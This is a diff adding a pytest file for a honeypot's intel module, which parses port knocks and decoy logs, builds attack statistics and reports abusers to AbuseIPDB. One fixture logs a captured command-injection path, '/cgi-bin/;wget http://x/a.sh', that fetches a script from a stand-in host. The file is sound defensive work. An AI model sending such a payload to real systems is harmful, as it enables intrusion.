@@ -1,0 +1,111 @@
+"""攻擊情報：敲門紀錄、誘餌紀錄、整理、AbuseIPDB 回報。"""
+from __future__ import annotations
+
+import json
+import time
+
+from plughub import intel as im
+
+NOW = 1_800_000_000.0
+
+
+def test_parse_knocks():
+    txt = ("1.2.3.4,tcp:22 timeout 86000 packets 5 bytes 300\n10.0.2.5,udp:53 timeout 1 packets 1 bytes 1\n"
+           "5.6.7.8,udp:1194 timeout 9 packets 0 bytes 0\nhash junk\n")
+    assert im.parse_knocks(txt) == [("1.2.3.4", "tcp", 22, 5), ("5.6.7.8", "udp", 1194, 0)]
+
+
+def test_read_new_follows_and_rotates(tmp_path):
+    f = tmp_path / "e.jsonl"
+    f.write_text('{"ip":"1.1.1.9","svc":"ssh"}\n{"ip":"-","svc":"decoy"}\n{"ip":"2.2.2.2"', "utf-8")
+    st: dict = {}
+    assert [e["ip"] for e in im.read_new(f, st)] == ["1.1.1.9"]  # 沒寫完的最後一行下次再讀
+    with open(f, "a") as fh:
+        fh.write(',"svc":"http"}\n')
+    assert [e["ip"] for e in im.read_new(f, st)] == ["2.2.2.2"]
+    assert im.read_new(f, st) == []
+    f.unlink()
+    f.write_text('{"ip":"3.3.3.3"}\n', "utf-8")  # 換了新檔
+    assert [e["ip"] for e in im.read_new(f, st)] == ["3.3.3.3"]
+
+
+def _intel(tmp_path, events):
+    (tmp_path / "decoy").mkdir()
+    (tmp_path / "decoy" / "events.jsonl").write_text("".join(json.dumps(e) + "\n" for e in events), "utf-8")
+    it = im.Intel(tmp_path)
+    it.ingest_decoy()
+    return it
+
+
+EVENTS = [
+    {"t": NOW - 100, "ip": "9.9.9.1", "svc": "ssh", "kind": "client", "user": "root", "ver": "SSH-2.0-Go"},
+    {"t": NOW - 99, "ip": "9.9.9.1", "svc": "ssh", "kind": "login", "user": "root", "pass": "123456", "ver": "SSH-2.0-Go"},
+    {"t": NOW - 98, "ip": "9.9.9.2", "svc": "telnet", "kind": "login", "user": "admin", "pass": "admin"},
+    {"t": NOW - 97, "ip": "8.8.4.4", "svc": "http", "kind": "request", "method": "GET", "path": "/cgi-bin/;wget http://x/a.sh", "ua": "curl/8", "fp": "aa"},
+    {"t": NOW - 96, "ip": "7.7.7.7", "svc": "http", "kind": "request", "method": "GET", "path": "/mcp", "ua": "python", "fp": "aa"},
+    {"t": NOW - 95, "ip": "6.6.6.6", "svc": "http", "kind": "request", "method": "GET", "path": "/", "fp": "bb"},
+]
+
+
+def test_stats(tmp_path):
+    it = _intel(tmp_path, EVENTS)
+    it.add_knocks([("9.9.9.1", "tcp", 22, 4), ("5.5.5.5", "tcp", 23, 2), ("1.1.1.1", "tcp", 23, 9)], NOW)
+    it.add_knocks([("5.5.5.5", "tcp", 23, 1)], NOW)  # 同一天：留最大的
+    geo = lambda ip: {"country": "TW" if ip == "5.5.5.5" else "CN"}  # noqa: E731
+    asn = lambda ip: {"asn": 4134, "org": "Chinanet"}  # noqa: E731
+    s = it.stats(NOW - 86400, NOW + 1, geo, asn, lambda ip: ["blde"] if ip == "9.9.9.1" else [], skip={"1.1.1.1"})
+    assert s["ips"] == 6 and s["knock_ips"] == 2
+    assert s["ports"][0] == {"port": "tcp 22", "ips": 1, "pkts": 4} or s["ports"][0]["port"] == "tcp 23"
+    assert dict(s["pairs"]) == {"root / 123456": 1, "admin / admin": 1}
+    assert ("SSH-2.0-Go", 2) in s["tools"]
+    assert s["clusters"] == [{"fp": "aa", "ips": 2}]
+    assert s["exploit_ips"] == 1 and s["taiwan"] == ["5.5.5.5"]
+    assert "/mcp" in s["new_paths"]
+    assert s["top"][0]["ip"] == "9.9.9.1" and s["top"][0]["tags"] == ["blde"]
+    assert s["countries"][0][0] == "CN" and s["orgs"][0][0] == "AS4134 Chinanet"
+
+
+def test_abuse_report_once_per_week(tmp_path):
+    it = _intel(tmp_path, EVENTS)
+    posted = []
+    n = it.abuse_report("k", NOW, post=lambda key, what, data: posted.append(data), can=lambda ip: ip != "9.9.9.2")
+    assert n == 2  # 9.9.9.1 試 SSH、8.8.4.4 帶攻擊內容；9.9.9.2 不能報（家人）；/mcp、/ 只是看看
+    by = {p["ip"]: p for p in posted}
+    assert by["9.9.9.1"]["categories"] == "18,22" and "SSH login" in by["9.9.9.1"]["comment"]
+    assert by["8.8.4.4"]["categories"] == "21,15"
+    assert all("家" not in p["comment"] for p in posted)
+    assert it.abuse_report("k", NOW + 3600, post=lambda *a: posted.append(a), can=lambda ip: ip != "9.9.9.2") == 0  # 7 天內不再報
+
+
+def test_abuse_error_kept(tmp_path):
+    it = _intel(tmp_path, EVENTS)
+
+    def boom(*a):
+        raise RuntimeError("429")
+    assert it.abuse_report("k", NOW, post=boom) == 0
+    assert "429" in it.s["error"] and it.s["reported"] == {}
+
+
+def test_abuse_check_cache(tmp_path):
+    it = _intel(tmp_path, [])
+    calls = []
+
+    def get(key, what, data):
+        calls.append(data["ipAddress"])
+        return {"data": {"abuseConfidenceScore": 100, "totalReports": 50, "usageType": "Data Center", "isp": "X"}}
+    assert it.abuse_check("k", ["1.2.3.4"], NOW, get=get)["1.2.3.4"]["score"] == 100
+    it.abuse_check("k", ["1.2.3.4"], NOW + 3600, get=get)
+    assert calls == ["1.2.3.4"]
+
+
+def test_prune(tmp_path):
+    it = _intel(tmp_path, [{"t": NOW - 100 * 86400, "ip": "1.2.3.4", "svc": "ssh", "kind": "login"}])
+    it.add_knocks([("1.2.3.4", "tcp", 22, 1)], NOW - 100 * 86400)
+    it.prune(NOW)
+    assert it.status()["decoy_rows"] == 0 and it.status()["knock_rows"] == 0
+
+
+def test_abuse_text():
+    assert im.abuse_cats("http", {"request"}, False) == [14, 21]
+    assert im.abuse_comment("telnet", 3, False) == "Honeypot: Telnet login attempts (3 in 24h)"
+    assert time.time() > 0
